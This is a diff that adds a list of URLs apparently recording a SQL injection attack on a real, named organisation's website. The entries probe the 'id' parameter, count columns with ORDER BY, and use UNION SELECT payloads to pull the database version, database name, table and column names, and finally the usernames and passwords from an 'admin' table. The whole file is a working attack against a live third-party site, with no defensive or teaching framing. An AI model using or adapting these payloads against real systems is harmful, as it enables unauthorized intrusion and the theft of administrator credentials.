@@ -1,0 +1,26 @@
+https://www.burobd.org/network-and-linkages.php?id=8
+https://www.burobd.org/network-and-linkages.php?id=8'
+https://www.burobd.org/network-and-linkages.php?id=8 order by 1--
+https://www.burobd.org/network-and-linkages.php?id=8 order by 10--
+https://www.burobd.org/network-and-linkages.php?id=8 order by 20--
+https://www.burobd.org/network-and-linkages.php?id=8 order by 100--
+https://www.burobd.org/network-and-linkages.php?id=8' order by 100--++
+https://www.burobd.org/network-and-linkages.php?id=8' order by 20--++
+https://www.burobd.org/network-and-linkages.php?id=8' order by 15--++
+https://www.burobd.org/network-and-linkages.php?id=8' order by 10--++
+https://www.burobd.org/network-and-linkages.php?id=8' order by 5--++
+https://www.burobd.org/network-and-linkages.php?id=8' order by 7--++
+https://www.burobd.org/network-and-linkages.php?id=8' order by 9--++ (crashed)
+https://www.burobd.org/network-and-linkages.php?id=8' order by 8--++  (no crash)
+https://www.burobd.org/network-and-linkages.php?id=8' union all select 1,2,3,4,5,6,7,8--++
+https://www.burobd.org/network-and-linkages.php?id=-8' union all select 1,2,3,4,5,6,7,8--++
+
+https://www.burobd.org/network-and-linkages.php?id=-8' union all select 1,2,version(),4,5,6,7,8--++
+https://www.burobd.org/network-and-linkages.php?id=-8' union all select 1,2,database(),4,5,6,7,8--++
+
+https://www.burobd.org/network-and-linkages.php?id=-8' union all select 1,2,group_concat(table_name),4,5,6,7,8 from information_schema.tables where table_schema=database()--++
+https://www.burobd.org/network-and-linkages.php?id=-8' union all select 1,2,group_concat(column_name),4,5,6,7,8 from information_schema.columns where table_name='admin'--++
+
+https://www.burobd.org/network-and-linkages.php?id=-8' union all select 1,2,group_concat(id,user,username,password),4,5,6,7,8 from admin--++
+
+https://www.burobd.org/network-and-linkages.php?id=-8' union all select 1,2,group_concat(id,0x3a,user,0x3a,username,0x3a,password),4,5,6,7,8 from admin--++
